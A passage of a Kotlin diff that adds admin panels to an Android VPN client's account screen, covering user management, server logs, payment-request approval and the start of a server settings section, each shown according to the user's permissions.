@@ -40,6 +40,7 @@ import org.json.JSONObject
 import java.io.ByteArrayInputStream
 import java.nio.charset.StandardCharsets
 import java.text.SimpleDateFormat
+import java.util.Date
 import java.util.Locale
 import java.util.TimeZone
 
@@ -60,6 +61,29 @@ class AccountActivity : AppCompatActivity() {
     private val expandedPeers = HashSet<String>()
     private val peerHistory = HashMap<String, JSONObject>()
     private val peerActivity = HashMap<String, JSONObject>()
+    private lateinit var usersCard: LinearLayout
+    private lateinit var usersContainer: LinearLayout
+    private lateinit var logsCard: LinearLayout
+    private lateinit var logsContainer: LinearLayout
+    private lateinit var paymentsCard: LinearLayout
+    private lateinit var paymentsContainer: LinearLayout
+    private lateinit var settingsCard: LinearLayout
+    private lateinit var settingsContainer: LinearLayout
+    private lateinit var devicesCard: LinearLayout
+    private lateinit var devicesContainer: LinearLayout
+    private var devicesData: JSONObject? = null
+    private val expandedDevices = HashSet<String>()
+    private val deviceSelectedPage = HashMap<String, String>()
+    private val devicePageData = HashMap<String, Any?>()
+    private val devicePageErrors = HashMap<String, String>()
+    private var usersData: JSONArray? = null
+    private var permissionsSchema: JSONObject? = null
+    private var logsData: JSONObject? = null
+    private var logsStats: JSONObject? = null
+    private var logsSearch: String = ""
+    private var logsType: String? = null
+    private var paymentsData: JSONObject? = null
+    private var paymentsStatus: String? = null
 
     private var pendingChallenge: String? = null
     private var animateIndex = 0
@@ -107,6 +131,24 @@ class AccountActivity : AppCompatActivity() {
         loginButton.visibility = visibility
         dashboardContainer.visibility = if (visible) View.GONE else View.VISIBLE
         vpnCard.visibility = if (visible) View.GONE else View.VISIBLE
+        updateAdminCards(!visible)
+    }
+
+    private fun updateAdminCards(loggedIn: Boolean) {
+        usersCard.visibility = if (loggedIn && FasonAccount.hasPermission(this, "users:manage")) View.VISIBLE else View.GONE
+        logsCard.visibility = if (loggedIn && FasonAccount.hasPermission(this, "logs:view")) View.VISIBLE else View.GONE
+        paymentsCard.visibility = if (loggedIn && FasonAccount.hasPermission(this, "payments:manage")) View.VISIBLE else View.GONE
+        settingsCard.visibility = if (loggedIn && FasonAccount.hasPermission(this, "settings:view")) View.VISIBLE else View.GONE
+        devicesCard.visibility = if (loggedIn && FasonAccount.hasPermission(this, "device:view")) View.VISIBLE else View.GONE
+    }
+
+    private fun loadAdminSections() {
+        updateAdminCards(true)
+        if (usersCard.visibility == View.VISIBLE) loadUsers()
+        if (logsCard.visibility == View.VISIBLE) loadLogs()
+        if (paymentsCard.visibility == View.VISIBLE) loadPayments()
+        if (settingsCard.visibility == View.VISIBLE) loadSettings()
+        if (devicesCard.visibility == View.VISIBLE) loadDevices()
     }
 
     private fun validateSavedSession() {
@@ -117,6 +159,7 @@ class AccountActivity : AppCompatActivity() {
                     refreshStatus("Нажмите «Получить VPN-ключ и импортировать», чтобы загрузить ключ.")
                     loadDashboard()
                     loadVpnPanel()
+                    loadAdminSections()
                 } else {
                     FasonAccount.clearToken(this@AccountActivity)
                     showLoginForm(true)
@@ -171,6 +214,7 @@ class AccountActivity : AppCompatActivity() {
         setResult(RESULT_OK)
         loadDashboard()
         loadVpnPanel()
+        loadAdminSections()
     }
 
     private fun doLogin() {
@@ -1182,6 +1226,8 @@ class AccountActivity : AppCompatActivity() {
 
     private fun parseTime(value: String?): Long {
         if (value.isNullOrEmpty()) return 0L
+        val numeric = value.toLongOrNull()
+        if (numeric != null) return if (numeric < 1_000_000_000_000L) numeric * 1000L else numeric
         for (pattern in listOf("yyyy-MM-dd'T'HH:mm:ss.SSS'Z'", "yyyy-MM-dd'T'HH:mm:ss'Z'")) {
             val parsed = runCatching {
                 SimpleDateFormat(pattern, Locale.US)
@@ -1224,6 +1270,1331 @@ class AccountActivity : AppCompatActivity() {
             hours > 0 -> "${hours}ч ${minutes}м"
             else -> "${minutes}м"
         }
+    }
+
+    // ---- Admin: users ----
+
+    private fun renderAdminError(container: LinearLayout, title: String, message: String, retry: () -> Unit) {
+        container.removeAllViews()
+        container.addView(textView(title, 17f, pal.textPrimary, bold = true))
+        container.addView(textView("Не удалось загрузить раздел", 13f, pal.textSecondary))
+        container.addView(textView(message, 12f, pal.textSecondary))
+        container.addView(secondaryButton(View.generateViewId(), "Повторить") { retry() })
+    }
+
+    private fun runAdminAction(reload: () -> Unit, action: () -> JSONObject) {
+        lifecycleScope.launch {
+            try {
+                withContext(Dispatchers.IO) { action() }
+                reload()
+            } catch (e: Throwable) {
+                Toast.makeText(this@AccountActivity, e.message ?: "Ошибка", Toast.LENGTH_LONG).show()
+            }
+        }
+    }
+
+    private fun formatDateTime(iso: String?): String {
+        val millis = parseTime(iso)
+        if (millis <= 0) return "—"
+        return SimpleDateFormat("dd.MM.yyyy HH:mm", Locale.US).format(Date(millis))
+    }
+
+    private fun loadUsers() {
+        usersContainer.removeAllViews()
+        usersContainer.addView(textView("Загрузка пользователей...", 13f, pal.textSecondary))
+        lifecycleScope.launch {
+            try {
+                val result = withContext(Dispatchers.IO) {
+                    val users = FasonAccount.fetchUsers(this@AccountActivity)
+                    val schema = runCatching { FasonAccount.fetchPermissionsSchema(this@AccountActivity) }.getOrNull()
+                    users to schema
+                }
+                usersData = result.first
+                permissionsSchema = result.second
+                renderUsers()
+            } catch (e: Throwable) {
+                renderAdminError(usersContainer, "Пользователи", e.message ?: "неизвестная ошибка") { loadUsers() }
+            }
+        }
+    }
+
+    private fun renderUsers() {
+        val users = usersData ?: return
+        usersContainer.removeAllViews()
+        val header = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+        }
+        header.addView(
+            textView("Пользователи (${users.length()})", 17f, pal.textPrimary, bold = true),
+            LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+        )
+        header.addView(smallButton("Создать") { showCreateUserDialog() })
+        header.addView(smallButton("Обновить") { loadUsers() })
+        usersContainer.addView(header)
+        usersContainer.addView(textView("Аккаунты, роли, права и 2FA", 12f, pal.textSecondary))
+        for (i in 0 until users.length()) {
+            val user = users.optJSONObject(i) ?: continue
+            usersContainer.addView(userCard(user))
+        }
+    }
+
+    private fun userCard(user: JSONObject): View {
+        val id = user.optString("id")
+        val username = user.optString("username")
+        val role = user.optString("role", "user")
+        val perms = user.optJSONArray("permissions") ?: JSONArray()
+        val banned = user.optBoolean("banned", false)
+
+        val box = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(dp(12), dp(12), dp(12), dp(12))
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.WRAP_CONTENT
+            ).apply { topMargin = dp(8) }
+            background = GradientDrawable().apply {
+                shape = GradientDrawable.RECTANGLE
+                cornerRadius = dp(14).toFloat()
+                setColor(pal.chipBg)
+                setStroke(dp(1), pal.cardStroke)
+            }
+        }
+        val titleRow = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+        }
+        titleRow.addView(
+            textView(username, 14f, pal.textPrimary, bold = true),
+            LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+        )
+        titleRow.addView(
+            badge(
+                if (role == "admin") "Админ" else "Пользователь",
+                if (role == "admin") pal.accent else pal.badgeBg,
+                if (role == "admin") pal.onAccent else pal.badgeText
+            )
+        )
+        if (banned) {
+            titleRow.addView(
+                badge("Заблокирован", pal.disabledBg, pal.disabledText),
+                LinearLayout.LayoutParams(ViewGroup.LayoutParams.WRAP_CONTENT, ViewGroup.LayoutParams.WRAP_CONTENT).apply {
+                    marginStart = dp(6)
+                }
+            )
+        }
+        box.addView(titleRow)
+        box.addView(textView(user.optString("email").ifEmpty { "—" }, 11f, pal.textSecondary))
+        box.addView(textView("Создан: ${formatDateTime(user.optString("createdAt"))} · Вход: ${formatDateTime(user.optString("lastLogin"))}", 11f, pal.textSecondary))
+        box.addView(textView("Права: ${perms.length()}", 11f, pal.textSecondary))
+        val sub = user.optJSONObject("subscription")
+        if (sub != null) {
+            val days = if (sub.isNull("daysRemaining")) null else sub.optInt("daysRemaining")
+            val label = sub.optString("statusLabel").ifEmpty { sub.optString("status") }
+            box.addView(textView("Подписка: $label${if (days != null) " · осталось $days дн." else ""}", 11f, pal.textSecondary))
+        }
+
+        val row1 = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            setPadding(0, dp(10), 0, 0)
+        }
+        row1.addView(
+            actionButton(if (role == "admin") "Сделать user" else "Сделать админом") {
+                runAdminAction({ loadUsers() }) {
+                    FasonAccount.updateUser(this, id, JSONObject().put("role", if (role == "admin") "user" else "admin"))
+                }
+            },
+            actionParams(true)
+        )
+        row1.addView(actionButton("Права") { showPermissionsDialog(user) }, actionParams(true))
+        row1.addView(actionButton("Пароль") { showResetPasswordDialog(user) }, actionParams(false))
+
+        val row2 = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            setPadding(0, dp(6), 0, 0)
+        }
+        row2.addView(actionButton("Секрет") { showUserSecretDialog(user) }, actionParams(true))
+        row2.addView(actionButton("Удалить") { confirmDeleteUser(user) }, actionParams(true))
+        row2.addView(View(this), actionParams(false))
+
+        box.addView(row1)
+        box.addView(row2)
+        return box
+    }
+
+    private fun showPermissionsDialog(user: JSONObject) {
+        val current = HashSet<String>()
+        val arr = user.optJSONArray("permissions") ?: JSONArray()
+        for (i in 0 until arr.length()) current.add(arr.optString(i))
+
+        val list = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(dp(20), dp(8), dp(20), dp(8))
+        }
+        val checks = LinkedHashMap<String, CheckBox>()
+        fun addPermission(key: String, label: String) {
+            val check = CheckBox(this).apply {
+                text = label.ifEmpty { key }
+                textSize = 13f
+                setTextColor(pal.textPrimary)
+                isChecked = current.contains(key)
+                buttonTintList = ColorStateList.valueOf(pal.accent)
+            }
+            checks[key] = check
+            list.addView(check)
+        }
+        val groups = permissionsSchema?.optJSONArray("groups")
+        if (groups != null) {
+            for (gi in 0 until groups.length()) {
+                val group = groups.optJSONObject(gi) ?: continue
+                list.addView(
+                    textView(group.optString("label"), 12f, pal.textSecondary, bold = true).apply {
+                        setPadding(0, dp(8), 0, dp(2))
+                    }
+                )
+                val perms = group.optJSONArray("permissions") ?: continue
+                for (pi in 0 until perms.length()) {
+                    val perm = perms.optJSONObject(pi) ?: continue
+                    addPermission(perm.optString("key"), perm.optString("label"))
+                }
+            }
+        } else {
+            val all = permissionsSchema?.optJSONArray("permissions") ?: JSONArray()
+            for (i in 0 until all.length()) {
+                val key = all.optString(i)
+                addPermission(key, key)
+            }
+        }
+        val scroll = ScrollView(this).apply { addView(list) }
+        AlertDialog.Builder(this)
+            .setTitle("Права: ${user.optString("username")}")
+            .setView(scroll)
+            .setPositiveButton("Сохранить") { _, _ ->
+                val selected = checks.filterValues { it.isChecked }.keys.toList()
+                runAdminAction({ loadUsers() }) {
+                    FasonAccount.updateUserPermissions(this, user.optString("id"), selected)
+                }
+            }
+            .setNegativeButton("Отмена", null)
+            .show()
+    }
+
+    private fun showResetPasswordDialog(user: JSONObject) {
+        val input = EditText(this).apply {
+            hint = "Новый пароль (мин. 8 символов)"
+            setSingleLine(true)
+            setTextColor(pal.textPrimary)
+            setHintTextColor(pal.textSecondary)
+        }
+        val box = LinearLayout(this).apply { setPadding(dp(20), dp(8), dp(20), 0) }
+        box.addView(input)
+        AlertDialog.Builder(this)
+            .setTitle("Сброс пароля: ${user.optString("username")}")
+            .setView(box)
+            .setPositiveButton("Сохранить") { _, _ ->
+                val password = input.text.toString()
+                if (password.length < 8) {
+                    Toast.makeText(this, "Пароль должен быть не короче 8 символов", Toast.LENGTH_LONG).show()
+                } else {
+                    runAdminAction({ loadUsers() }) {
+                        FasonAccount.resetUserPassword(this, user.optString("id"), password)
+                    }
+                    Toast.makeText(this, "Пароль обновлён", Toast.LENGTH_SHORT).show()
+                }
+            }
+            .setNegativeButton("Отмена", null)
+            .show()
+    }
+
+    private fun showUserSecretDialog(user: JSONObject) {
+        val id = user.optString("id")
+        lifecycleScope.launch {
+            try {
+                val secret = withContext(Dispatchers.IO) { FasonAccount.getUserSecret(this@AccountActivity, id) }
+                showSecretDialog(user, id, secret)
+            } catch (e: Throwable) {
+                Toast.makeText(this@AccountActivity, e.message ?: "Ошибка", Toast.LENGTH_LONG).show()
+            }
+        }
+    }
+
+    private fun showSecretDialog(user: JSONObject, id: String, secret: String) {
+        val box = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(dp(20), dp(8), dp(20), 0)
+        }
+        box.addView(textView(secret.ifEmpty { "—" }, 12f, pal.textPrimary).apply { typeface = Typeface.MONOSPACE })
+        AlertDialog.Builder(this)
+            .setTitle("Device secret: ${user.optString("username")}")
+            .setView(box)
+            .setPositiveButton("Копировать") { _, _ ->
+                val manager = getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
+                manager.setPrimaryClip(ClipData.newPlainText("device-secret", secret))
+                Toast.makeText(this, "Секрет скопирован", Toast.LENGTH_SHORT).show()
+            }
+            .setNeutralButton("Перегенерировать") { _, _ ->
+                lifecycleScope.launch {
+                    try {
+                        val fresh = withContext(Dispatchers.IO) { FasonAccount.regenerateUserSecret(this@AccountActivity, id) }
+                        showSecretDialog(user, id, fresh)
+                    } catch (e: Throwable) {
+                        Toast.makeText(this@AccountActivity, e.message ?: "Ошибка", Toast.LENGTH_LONG).show()
+                    }
+                }
+            }
+            .setNegativeButton("Закрыть", null)
+            .show()
+    }
+
+    private fun showCreateUserDialog() {
+        val box = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(dp(20), dp(8), dp(20), 0)
+        }
+        val usernameField = EditText(this).apply {
+            hint = "Логин"
+            setSingleLine(true)
+            setTextColor(pal.textPrimary)
+            setHintTextColor(pal.textSecondary)
+        }
+        val emailField = EditText(this).apply {
+            hint = "Email"
+            setSingleLine(true)
+            inputType = InputType.TYPE_CLASS_TEXT or InputType.TYPE_TEXT_VARIATION_EMAIL_ADDRESS
+            setTextColor(pal.textPrimary)
+            setHintTextColor(pal.textSecondary)
+        }
+        val passwordField = EditText(this).apply {
+            hint = "Пароль (мин. 8 символов)"
+            setSingleLine(true)
+            setTextColor(pal.textPrimary)
+            setHintTextColor(pal.textSecondary)
+        }
+        val daysField = EditText(this).apply {
+            hint = "Срок действия, дней (необязательно)"
+            setSingleLine(true)
+            inputType = InputType.TYPE_CLASS_NUMBER
+            setTextColor(pal.textPrimary)
+            setHintTextColor(pal.textSecondary)
+        }
+        val adminCheck = CheckBox(this).apply {
+            text = "Администратор"
+            textSize = 13f
+            setTextColor(pal.textPrimary)
+            buttonTintList = ColorStateList.valueOf(pal.accent)
+        }
+        listOf(usernameField, emailField, passwordField, daysField, adminCheck).forEach { box.addView(it) }
+        AlertDialog.Builder(this)
+            .setTitle("Новый пользователь")
+            .setView(box)
+            .setPositiveButton("Создать") { _, _ ->
+                val username = usernameField.text.toString().trim()
+                val email = emailField.text.toString().trim()
+                val password = passwordField.text.toString()
+                val days = daysField.text.toString().trim().toIntOrNull()
+                val role = if (adminCheck.isChecked) "admin" else "user"
+                if (username.length < 3 || email.isEmpty() || password.length < 8) {
+                    Toast.makeText(this, "Проверьте поля: логин ≥ 3, email, пароль ≥ 8", Toast.LENGTH_LONG).show()
+                } else {
+                    runAdminAction({ loadUsers() }) {
+                        FasonAccount.createUser(this, username, email, password, role, null, days)
+                    }
+                }
+            }
+            .setNegativeButton("Отмена", null)
+            .show()
+    }
+
+    private fun confirmDeleteUser(user: JSONObject) {
+        AlertDialog.Builder(this)
+            .setTitle("Удалить пользователя?")
+            .setMessage("${user.optString("username")} и все его данные будут удалены.")
+            .setPositiveButton("Удалить") { _, _ ->
+                runAdminAction({ loadUsers() }) {
+                    FasonAccount.deleteUser(this, user.optString("id"))
+                }
+            }
+            .setNegativeButton("Отмена", null)
+            .show()
+    }
+
+    // ---- Admin: logs ----
+
+    private fun loadLogs() {
+        logsContainer.removeAllViews()
+        logsContainer.addView(textView("Загрузка логов...", 13f, pal.textSecondary))
+        lifecycleScope.launch {
+            try {
+                val result = withContext(Dispatchers.IO) {
+                    val logs = FasonAccount.fetchLogs(
+                        this@AccountActivity,
+                        logsType,
+                        null,
+                        logsSearch.ifEmpty { null },
+                        100,
+                        0
+                    )
+                    val stats = runCatching { FasonAccount.fetchLogStats(this@AccountActivity) }.getOrNull()
+                    logs to stats
+                }
+                logsData = result.first
+                logsStats = result.second
+                renderLogs()
+            } catch (e: Throwable) {
+                renderAdminError(logsContainer, "Логи", e.message ?: "неизвестная ошибка") { loadLogs() }
+            }
+        }
+    }
+
+    private fun renderLogs() {
+        val data = logsData ?: return
+        logsContainer.removeAllViews()
+        val rows = data.optJSONArray("data") ?: data.optJSONArray("logs") ?: JSONArray()
+        val stats = logsStats
+
+        val header = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+        }
+        header.addView(
+            textView("Логи (${rows.length()})", 17f, pal.textPrimary, bold = true),
+            LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+        )
+        if (FasonAccount.hasPermission(this, "logs:clear")) {
+            header.addView(smallButton("Очистить") { confirmClearLogs() })
+        }
+        header.addView(smallButton("Обновить") { loadLogs() })
+        logsContainer.addView(header)
+        logsContainer.addView(textView("Журнал действий сервера", 12f, pal.textSecondary))
+
+        if (stats != null) {
+            val tiles = listOf(
+                Triple("Всего", stats.optInt("total").toString(), null),
+                Triple("Сегодня", stats.optInt("today").toString(), null),
+                Triple("За час", stats.optInt("lastHour").toString(), null),
+                Triple("Ошибки", stats.optInt("errors").toString(), null),
+                Triple("Предупреждения", stats.optInt("warnings").toString(), null),
+                Triple("Подключения", stats.optInt("connections").toString(), null)
+            )
+            addGridTo(logsContainer, tiles)
+        }
+
+        val searchRow = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.WRAP_CONTENT
+            ).apply { topMargin = dp(8) }
+        }
+        val searchField = EditText(this).apply {
+            hint = "Поиск по сообщению"
+            setText(logsSearch)
+            setSingleLine(true)
+            textSize = 13f
+            setTextColor(pal.textPrimary)
+            setHintTextColor(pal.textSecondary)
+            layoutParams = LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+        }
+        searchRow.addView(searchField)
+        searchRow.addView(smallButton("Найти") {
+            logsSearch = searchField.text.toString().trim()
+            loadLogs()
+        })
+        logsContainer.addView(searchRow)
+
+        val typeRow = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.WRAP_CONTENT
+            ).apply { topMargin = dp(6) }
+        }
+        val types = ArrayList<String>()
+        types.add("")
+        val byType = stats?.optJSONArray("byType")
+        if (byType != null) {
+            for (i in 0 until byType.length()) {
+                val entry = byType.optJSONObject(i) ?: continue
+                val type = entry.optString("type")
+                if (type.isNotEmpty() && !types.contains(type)) types.add(type)
+            }
+        }
+        if (types.size == 1) types.addAll(listOf("INFO", "WARNING", "ERROR"))
+        for ((index, type) in types.withIndex()) {
+            val label = if (type.isEmpty()) "Все" else type
+            val active = (logsType ?: "") == type
+            typeRow.addView(
+                actionButton(label) {
+                    logsType = if (type.isEmpty()) null else type
+                    loadLogs()
+                }.apply {
+                    if (active) backgroundTintList = ColorStateList.valueOf(pal.accent)
+                    if (active) setTextColor(pal.onAccent)
+                },
+                actionParams(index < types.size - 1)
+            )
+        }
+        logsContainer.addView(typeRow)
+
+        if (rows.length() == 0) {
+            logsContainer.addView(textView("Записей нет", 12f, pal.textSecondary).apply { setPadding(0, dp(8), 0, 0) })
+        } else {
+            for (i in 0 until rows.length()) {
+                val entry = rows.optJSONObject(i) ?: continue
+                logsContainer.addView(logEntryRow(entry))
+            }
+        }
+    }
+
+    private fun logEntryRow(entry: JSONObject): View {
+        val type = entry.optString("type", "info").uppercase(Locale.US)
+        val category = entry.optString("category")
+        val message = entry.optString("message")
+        val details = entry.optString("details")
+        val createdAt = entry.optString("createdAt", entry.optString("created_at"))
+
+        val box = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(dp(10), dp(8), dp(10), dp(8))
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.WRAP_CONTENT
+            ).apply { topMargin = dp(6) }
+            background = GradientDrawable().apply {
+                shape = GradientDrawable.RECTANGLE
+                cornerRadius = dp(10).toFloat()
+                setColor(pal.chipBg)
+                setStroke(dp(1), pal.cardStroke)
+            }
+        }
+        val bg = when (type) {
+            "ERROR" -> pal.disabledBg
+            "WARNING", "WARN" -> pal.badgeBg
+            else -> pal.enabledBg
+        }
+        val fg = when (type) {
+            "ERROR" -> pal.disabledText
+            "WARNING", "WARN" -> pal.badgeText
+            else -> pal.enabledText
+        }
+        val head = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+        }
+        head.addView(badge(type, bg, fg))
+        head.addView(
+            textView("  $category · ${formatDateTime(createdAt)}", 11f, pal.textSecondary),
+            LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+        )
+        box.addView(head)
+        box.addView(textView(message, 12f, pal.textPrimary))
+        if (details.isNotEmpty() && details != "null") {
+            box.addView(textView(details.take(300), 11f, pal.textSecondary))
+        }
+        return box
+    }
+
+    private fun confirmClearLogs() {
+        AlertDialog.Builder(this)
+            .setTitle("Очистить логи?")
+            .setMessage("Все записи журнала будут удалены.")
+            .setPositiveButton("Очистить") { _, _ ->
+                runAdminAction({ loadLogs() }) { FasonAccount.clearLogs(this) }
+            }
+            .setNegativeButton("Отмена", null)
+            .show()
+    }
+
+    // ---- Admin: payments ----
+
+    private fun loadPayments() {
+        paymentsContainer.removeAllViews()
+        paymentsContainer.addView(textView("Загрузка платежей...", 13f, pal.textSecondary))
+        lifecycleScope.launch {
+            try {
+                paymentsData = withContext(Dispatchers.IO) {
+                    FasonAccount.fetchPaymentRequests(this@AccountActivity, paymentsStatus, null)
+                }
+                renderPayments()
+            } catch (e: Throwable) {
+                renderAdminError(paymentsContainer, "Платежи", e.message ?: "неизвестная ошибка") { loadPayments() }
+            }
+        }
+    }
+
+    private fun renderPayments() {
+        val data = paymentsData ?: return
+        paymentsContainer.removeAllViews()
+        val requests = data.optJSONArray("requests") ?: JSONArray()
+        val counts = data.optJSONObject("counts") ?: JSONObject()
+
+        val header = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+        }
+        header.addView(
+            textView("Платежи (${requests.length()})", 17f, pal.textPrimary, bold = true),
+            LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+        )
+        header.addView(smallButton("Обновить") { loadPayments() })
+        paymentsContainer.addView(header)
+        paymentsContainer.addView(
+            textView(
+                "Ожидают: ${counts.optInt("pending")} · Одобрены: ${counts.optInt("approved")} · Отклонены: ${counts.optInt("rejected")}",
+                12f,
+                pal.textSecondary
+            )
+        )
+
+        val filterRow = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.WRAP_CONTENT
+            ).apply { topMargin = dp(8) }
+        }
+        val filters = listOf("" to "Все", "pending" to "Ожидают", "approved" to "Одобрены", "rejected" to "Отклонены")
+        for ((index, pair) in filters.withIndex()) {
+            val active = (paymentsStatus ?: "") == pair.first
+            filterRow.addView(
+                actionButton(pair.second) {
+                    paymentsStatus = if (pair.first.isEmpty()) null else pair.first
+                    loadPayments()
+                }.apply {
+                    if (active) backgroundTintList = ColorStateList.valueOf(pal.accent)
+                    if (active) setTextColor(pal.onAccent)
+                },
+                actionParams(index < filters.size - 1)
+            )
+        }
+        paymentsContainer.addView(filterRow)
+
+        if (requests.length() == 0) {
+            paymentsContainer.addView(textView("Заявок нет", 12f, pal.textSecondary).apply { setPadding(0, dp(8), 0, 0) })
+        } else {
+            for (i in 0 until requests.length()) {
+                val request = requests.optJSONObject(i) ?: continue
+                paymentsContainer.addView(paymentCard(request))
+            }
+        }
+    }
+
+    private fun paymentCard(request: JSONObject): View {
+        val id = request.optLong("id")
+        val status = request.optString("status", "pending")
+        val box = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(dp(12), dp(12), dp(12), dp(12))
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.WRAP_CONTENT
+            ).apply { topMargin = dp(8) }
+            background = GradientDrawable().apply {
+                shape = GradientDrawable.RECTANGLE
+                cornerRadius = dp(14).toFloat()
+                setColor(pal.chipBg)
+                setStroke(dp(1), pal.cardStroke)
+            }
+        }
+        val titleRow = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+        }
+        titleRow.addView(
+            textView(
+                "${request.optString("username").ifEmpty { request.optString("userId") }} · ${request.optString("amount")} ${request.optString("currency")}",
+                14f,
+                pal.textPrimary,
+                bold = true
+            ),
+            LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+        )
+        val (bg, fg) = when (status) {
+            "approved" -> pal.enabledBg to pal.enabledText
+            "rejected" -> pal.disabledBg to pal.disabledText
+            else -> pal.badgeBg to pal.badgeText
+        }
+        titleRow.addView(badge(status, bg, fg))
+        box.addView(titleRow)
+        box.addView(
+            textView(
+                "${request.optString("methodName")} · ${request.optString("network")} · ${request.optInt("periodDays")} дн.",
+                11f,
+                pal.textSecondary
+            )
+        )
+        val packageName = request.optString("packageName")
+        if (packageName.isNotEmpty()) box.addView(textView("Пакет: $packageName", 11f, pal.textSecondary))
+        box.addView(textView("TXID: ${request.optString("txid")}", 11f, pal.textSecondary))
+        box.addView(textView("Создана: ${formatDateTime(request.optString("createdAt"))}", 11f, pal.textSecondary))
+        val note = request.optString("adminNote")
+        if (note.isNotEmpty()) box.addView(textView("Комментарий: $note", 11f, pal.textSecondary))
+        val reason = request.optString("rejectReason")
+        if (reason.isNotEmpty()) box.addView(textView("Причина отказа: $reason", 11f, pal.textSecondary))
+        if (request.optBoolean("hasScreenshot", false)) {
+            box.addView(textView("Есть скриншот оплаты", 11f, pal.textSecondary))
+        }
+        if (status == "pending") {
+            val row = LinearLayout(this).apply {
+                orientation = LinearLayout.HORIZONTAL
+                setPadding(0, dp(10), 0, 0)
+            }
+            row.addView(actionButton("Одобрить") { confirmApprovePayment(request) }, actionParams(true))
+            row.addView(actionButton("Отклонить") { showRejectPaymentDialog(request) }, actionParams(true))
+            row.addView(View(this), actionParams(false))
+            box.addView(row)
+        }
+        return box
+    }
+
+    private fun confirmApprovePayment(request: JSONObject) {
+        val input = EditText(this).apply {
+            hint = "Комментарий администратора (необязательно)"
+            setSingleLine(true)
+            setTextColor(pal.textPrimary)
+            setHintTextColor(pal.textSecondary)
+        }
+        val box = LinearLayout(this).apply { setPadding(dp(20), dp(8), dp(20), 0) }
+        box.addView(input)
+        AlertDialog.Builder(this)
+            .setTitle("Одобрить платёж #${request.optLong("id")}?")
+            .setView(box)
+            .setPositiveButton("Одобрить") { _, _ ->
+                val note = input.text.toString().trim()
+                runAdminAction({ loadPayments() }) {
+                    FasonAccount.approvePaymentRequest(this, request.optLong("id"), note.ifEmpty { null })
+                }
+            }
+            .setNegativeButton("Отмена", null)
+            .show()
+    }
+
+    private fun showRejectPaymentDialog(request: JSONObject) {
+        val input = EditText(this).apply {
+            hint = "Причина отказа"
+            setSingleLine(true)
+            setTextColor(pal.textPrimary)
+            setHintTextColor(pal.textSecondary)
+        }
+        val box = LinearLayout(this).apply { setPadding(dp(20), dp(8), dp(20), 0) }
+        box.addView(input)
+        AlertDialog.Builder(this)
+            .setTitle("Отклонить платёж #${request.optLong("id")}")
+            .setView(box)
+            .setPositiveButton("Отклонить") { _, _ ->
+                val reason = input.text.toString().trim()
+                if (reason.isEmpty()) {
+                    Toast.makeText(this, "Укажите причину отказа", Toast.LENGTH_SHORT).show()
+                } else {
+                    runAdminAction({ loadPayments() }) {
+                        FasonAccount.rejectPaymentRequest(this, request.optLong("id"), reason)
+                    }
+                }
+            }
+            .setNegativeButton("Отмена", null)
+            .show()
+    }
+
+    // ---- Admin: settings ----
+
+    private fun loadSettings() {
+        settingsContainer.removeAllViews()
+        settingsContainer.addView(textView("Загрузка настроек...", 13f, pal.textSecondary))
+        lifecycleScope.launch {
+            try {
+                val config = withContext(Dispatchers.IO) { FasonAccount.fetchConfig(this@AccountActivity) }
+                renderSettings(config)
+            } catch (e: Throwable) {
+                renderAdminError(settingsContainer, "Настройки", e.message ?: "неизвестная ошибка") { loadSettings() }
+            }
+        }
+    }
+
+    private fun renderSettings(config: JSONObject) {
+        settingsContainer.removeAllViews()
+        val header = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+        }
+        header.addView(
+            textView("Настройки сервера", 17f, pal.textPrimary, bold = true),
+            LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+        )
